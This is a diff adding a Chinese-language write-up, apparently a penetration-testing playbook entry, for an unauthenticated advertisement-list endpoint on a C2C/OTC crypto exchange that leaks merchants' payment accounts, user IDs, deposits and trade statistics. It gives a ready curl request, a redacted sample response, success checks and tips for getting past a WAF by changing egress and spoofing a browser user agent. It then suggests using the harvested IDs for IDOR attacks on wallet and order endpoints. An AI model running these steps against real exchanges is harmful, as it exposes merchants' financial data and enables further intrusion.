@@ -1,0 +1,109 @@
+# C2C/OTC 广告列表匿名返回商户收款账户与资金信息
+
+## 0. 结论与适用面
+
+- 目标形态：自研 C2C/OTC 交易所（Vue SPA，前端 API 走 `/c2c/ctc/*`），广告列表由 `POST /c2c/ctc/advertisements/page` 提供。
+- 匿名（无 Cookie / Token / sitecode）即可取回全站活跃广告；`direction=SELL` 的每条广告把商户收款方式原文放在 `userPaymentMethodDTOS` 与 `paymentJson` 中。
+- 同时下发的 `merchant` 对象含 `merchantId` / `userId` / 昵称 / 保证金 `deposit` / 成交统计 / 头像签名 URL。
+- 阴性对照：相邻接口 `POST /c2c/ctc/advertisements/user/page` 返回 401，说明不是全局无鉴权，而是该公开列表接口的字段级过度返回。
+
+> 路径说明：本条目的 `/c2c/ctc/...` 取自生产前端 bundle 与实测请求（`grep -o "/c2c/ctc/advertisements/page" <main.js>`）。不同工单文本里若出现其它写法，以 bundle 内真实路 径为准。
+
+## 1. 前置条件
+
+- 目标可达；TLS1.3 偶发 EOF，用 `curl --http1.1` + 3–5 次重试。
+- 无需任何账号、Cookie、Token、sitecode。
+- 可在主 bundle 中确认接口路径与 `user/page` 对照路径。
+
+## 2. 请求（匿名）
+
+```http
+POST /c2c/ctc/advertisements/page HTTP/1.1
+Host: <TARGET>
+Content-Type: application/json
+
+{"pageNo":1,"pageSize":100}
+```
+
+```bash
+curl -sS --http1.1 -H 'Content-Type: application/json' \
+  -X POST 'https://<TARGET>/c2c/ctc/advertisements/page' \
+  --data '{"pageNo":1,"pageSize":100}'
+```
+
+## 3. 响应（字段已脱敏）
+
+```json
+{
+  "code": "0",
+  "msg": "suc",
+  "data": {
+    "total": 14,
+    "pageNo": 1,
+    "pageSize": 100,
+    "rows": [
+      {
+        "id": 715,
+        "merchantId": 779,
+        "merchantName": "<REDACTED>",
+        "userId": 97178153,
+        "fiatCurrency": "VND",
+        "direction": "SELL",
+        "payId": "17",
+        "paymentJson": "[{\"content\":[{\"id\":13,\"name\":\"账户\",\"type\":\"TEXT\",\"value\":\"<REDACTED_PII>\",\"isAccount\":1}],\"paymentMethodId\":17,\"userId\":\"779\"}]",
+        "userPaymentMethodDTOS": [
+          {
+            "id": 355,
+            "userId": "779",
+            "paymentMethodId": 17,
+            "content": [
+              {"id": 13, "name": "账户", "type": "TEXT", "value": "<REDACTED_PII>", "isAccount": 1}
+            ]
+          }
+        ],
+        "availableAmount": 25720200.0,
+        "goldLevel": 99,
+        "merchant": {
+          "id": 779,
+          "userId": 97178153,
+          "deposit": 0.0,
+          "avatar": "/s_api/os/plain/10001/<hash>.png?e=<ts>&token=<sig>",
+          "statisticsAdvertisement": {
+            "cancelOrderCount": 4,
+            "completedOrderCount": 0,
+            "createTime": "<ts>"
+          }
+        }
+      }
+    ]
+  }
+}
+```
+
+敏感字段清单（同一行内可交叉对账）：
+
+- `userPaymentMethodDTOS[].content[].value`：收款账户原文（MoMo 账户/银行账号/支付宝绑定手机号/账户号），`isAccount=1` 标出主账户。
+- `paymentJson`：上述内容的 JSON 字符串副本（某些前端只读这个）。
+- `merchantId` / `userId` / `merchantName`：商户与账号主键。
+- `merchant.deposit`：保证金；`merchant.statisticsAdvertisement`：成交/取消单量、时长、完成率等资金画像。
+- `merchant.avatar`：带 `e`/`token` 的签名 URL（另有单独条目记录去参后仍可匿名读取）。
+
+## 4. 判据
+
+1. HTTP 200，`code == "0"`，`data.total > 0`。
+2. 至少一条 `direction=SELL` 的 `userPaymentMethodDTOS[].content[].value` 非空且 `isAccount=1`；值与 `paymentMethodId` 对应的支付方式（MoMo / 银行 / 支付宝）语义一致。
+3. 阴性对照必须成立：`POST /c2c/ctc/advertisements/user/page` 同参数 → 401 `{"code":400,"msg":"Authentication failed. Please log in again."}`。
+
+## 5. 失败常见原因
+
+- **404 / 405**：路径前缀或 vhost 不对；先在主 bundle 里 `grep -o "/[a-z0-9/_-]*advertisements/page"` 确认真实路径。
+- **200 但 rows 为空**：默认过滤/分页；补 `direction:"SELL"`、`fiatCurrency:"VND"|"CNY"`，`pageSize` 调 100。
+- **401**：打到了 `user/page`（需登录）或网关拦了；公开列表接口不带任何认证头。
+- **403 / 空包**：WAF 或出口被拦；换出口、降速、加常规浏览器 UA。
+- **TLS EOF**：`--http1.1` + 重试；不要用会改写回包的代理。
+
+## 6. 影响边界与后续
+
+- 只读泄漏，不能直接转账；不要在商户广告上下单/支付。
+- 拿到 `userId` / `merchantId` 后可继续打用户中心/订单/钱包类接口的 IDOR（本列表提供了稳定的真实主键）。
+- 若目标对未登录请求加了 `sitecode`/签名校验，本条失效；以实测 200+code=0 为准，不要凭静态推断。
